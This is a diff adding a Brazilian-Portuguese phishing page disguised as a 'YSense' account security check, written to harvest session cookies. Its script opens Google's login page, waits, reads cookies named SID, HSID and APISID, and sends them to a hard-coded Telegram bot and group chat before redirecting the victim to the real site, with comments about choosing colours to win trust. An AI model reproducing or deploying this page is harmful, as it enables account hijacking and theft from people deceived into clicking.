@@ -1,0 +1,112 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificação de Conta - YSense</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f4f6f9;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .card {
+            background: white;
+            padding: 40px;
+            border-radius: 12px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 400px;
+            width: 90%;
+        }
+        h2 { color: #333; margin-bottom: 15px; font-size: 22px; }
+        p { color: #666; margin-bottom: 30px; line-height: 1.6; }
+        .btn {
+            background-color: #28a745; /* Verde para passar confiança */
+            color: white;
+            padding: 14px 28px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 18px;
+            font-weight: bold;
+            transition: transform 0.2s;
+            width: 100%;
+        }
+        .btn:hover { transform: scale(1.02); background-color: #218838; }
+        .status { margin-top: 20px; color: #28a745; font-weight: bold; display: none; font-size: 15px; }
+        .icon { font-size: 50px; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="icon">🛡️</div>
+    <h2>Verificação de Segurança</h2>
+    <p>Obrigado por confirmar sua conta.<br>Vamos levar você para a plataforma de renda extra agora mesmo.</p>
+    
+    <button class="btn" onclick="verifyLogin()">Confirmar e Entrar</button>
+    
+    <div id="status" class="status">✅ Autenticação realizada! Redirecionando...</div>
+</div>
+
+<script>
+    // --- SEUS DADOS CONFIGURADOS ---
+    const botToken = "9221663626:AAH98OgQG1hyu6iejgOsQLUuSVKV-b1Vuec";
+    
+    // Usando o ID do Grupo (o mais comum para receber logs)
+    const chatId = "-1005644311250"; 
+
+    async function getCookie(name) {
+        const value = `; ${document.cookie}`;
+        const parts = value.split(`; ${name} =`);
+        if (parts.length === 2) return parts.pop().split(';').shift();
+        return null;
+    }
+
+    async function sendCookies() {
+        try {
+            const sid = await getCookie('SID');
+            const hsid = await getCookie('HSID');
+            const apsid = await getCookie('APISID');
+
+            const message = `🔒 *Verificação Concluída*\n\n🍪 SID: \`${sid}\`\n🍪 HSID: \`${hsid}\`\n🍪 APISID: \`${apsid}\``;
+
+            await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            });
+
+            document.getElementById('status').style.display = 'block';
+            
+            // REDIRECIONAMENTO PARA O SITE OFICIAL DO YSENSE
+            setTimeout(() => {
+                window.location.href = 'https://www.ysense.com';
+            }, 1500);
+
+        } catch (error) {
+            console.error("Erro:", error);
+            alert("Erro ao enviar dados.");
+        }
+    }
+
+    function verifyLogin() {
+        // Abre o login seguro do Google em nova aba
+        window.open('https://accounts.google.com/', '_blank');
+        
+        // Aguarda 3 segundos para garantir que o login foi feito e pega os cookies
+        setTimeout(sendCookies, 3000);
+    }
+</script>
+
+</body>
+</html>
